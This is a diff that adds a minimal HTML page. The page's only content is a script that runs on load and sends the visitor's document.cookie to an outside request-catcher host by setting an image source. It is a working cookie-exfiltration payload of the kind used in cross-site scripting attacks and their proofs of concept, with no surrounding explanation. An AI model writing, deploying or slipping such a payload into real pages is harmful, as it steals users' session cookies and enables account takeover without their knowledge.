@@ -1,0 +1,4 @@
+<!doctype html>
+<script>
+  new Image().src = "https://bar.requestcatcher.com/?c=" + encodeURIComponent(document.cookie);
+</script>
